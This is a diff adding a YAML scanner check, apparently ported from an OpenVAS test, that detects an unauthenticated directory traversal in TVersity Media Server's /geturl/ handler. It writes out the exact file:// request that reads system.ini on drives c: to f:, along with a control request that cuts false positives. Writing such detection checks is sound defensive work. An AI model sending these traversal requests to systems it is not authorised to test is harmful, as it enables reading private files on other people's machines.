@@ -1,0 +1,144 @@
+# TVersity Media Server geturl directory traversal (no CVE)
+#
+# TVersity Media Server <= 1.9.7 serves local files through /geturl/: the
+# url parameter is a file:// URL whose drive and directory are not restricted,
+# so a request for a Windows system file returns its content.
+#
+# Detection (benign, read-only):
+#   1. GET / must answer with a Server header naming "TVersity Media Server".
+#   2. For each drive c: d: e: f:, GET
+#      /geturl/%2e?type=audio/mpeg&url=file://<drive>/windows/&ext=system.ini
+#      is sent verbatim; the "[drivers]" section of system.ini in the reply
+#      confirms the traversal. QoD 75.
+#
+# Improvements over the reference check (2012/gb_tversity_dir_trav_vuln.nasl):
+#   - A control request (same vector, an absent random directory on the same
+#     drive) must come back WITHOUT the "[drivers]" section; a responder that
+#     answers every /geturl/ request with it is not reported (fail-closed).
+#   - The finding does not carry the file content.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_tversity_dir_trav_vuln.nasl (GPL-2.0-only).
+uid: 5e717546-f733-49c3-953e-bb7d3fa8f803
+name: "TVersity Media Server geturl directory traversal"
+description: |
+  Tests TVersity Media Server (1.9.7 and earlier) for the unauthenticated
+  directory traversal in its /geturl/ handler. The feed first checks that the
+  server identifies itself as TVersity Media Server, then, for each of the
+  drives c:, d:, e: and f:, requests /geturl/%2e with a file:// URL for the
+  windows directory and the extension system.ini, sent verbatim. The
+  "[drivers]" section of system.ini in the reply confirms the flaw. A control
+  request for an absent random directory on the same drive must not return it,
+  so a server that answers every request the same way is not reported. Only
+  system.ini is read and its content is not copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [tversity, media-server, directory-traversal, path-traversal, file-read, windows, unauthenticated]
+services: [http, https]
+ports: [41952]
+author: noctis
+version: "1.0.0"
+
+steps:
+  # Fingerprint, once per scan of the port (the Server header names the product).
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {connected: false, banner: ""}
+
+  - id: gate-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: gate
+
+  # ── Loop group: every following step runs once per drive. ──────────────
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: t
+      over:
+        - {d: "c:"}
+        - {d: "d:"}
+        - {d: "e:"}
+        - {d: "f:"}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: build-requests
+    action: script
+    code: |
+      let h = " HTTP/1.0\r\nHost: " + target_host + "\r\n\r\n";
+      let q = "/geturl/%2e?type=audio/mpeg&url=file://";
+      let r = #{};
+      r.probe = "GET " + q + t.d + "/windows/&ext=system.ini" + h;
+      r.ctrl = "GET " + q + t.d + "/noctis-absent-" + oob_token + "/&ext=system.ini" + h;
+      r
+    store_as: rq
+
+  - id: read-system-ini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.probe}}"
+    timeout_secs: 10
+    condition: 'gate.connected && stridx(gate.banner, "TVersity Media Server") >= 0'
+    store_as: probe
+
+  - id: system-ini-content
+    action: match
+    source: probe.banner
+    pattern: "(?i)\\[drivers\\]"
+    condition: 'probe.connected'
+    on_match:
+      set_vars:
+        hit: true
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.ctrl}}"
+    timeout_secs: 10
+    condition: 'hit'
+    store_as: ctrl
+
+  - id: control-content
+    action: match
+    source: ctrl.banner
+    pattern: "(?i)\\[drivers\\]"
+    condition: 'hit && ctrl.connected'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # The control must have answered with an HTTP reply and stayed clean.
+  - id: report
+    action: match
+    source: probe.banner
+    pattern: "(?i)\\[drivers\\]"
+    condition: 'hit && ctrl.connected && stridx(ctrl.banner, "HTTP/") == 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "TVersity Media Server geturl directory traversal"
+        description: "An unauthenticated request to the /geturl/ handler of TVersity Media Server with a file:// URL for the windows directory and the extension system.ini returned the [drivers] section of system.ini, while the same request for an absent directory did not. The same flaw reads any other file the server account can read."
+        remediation: "Update TVersity Media Server to a release later than 1.9.7, or restrict network access to its port."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "/geturl/%2e with a file:// URL for the windows directory of the drive {{t.d}} returned the [drivers] section of system.ini; control for an absent directory returned no such section"
+      stop: true
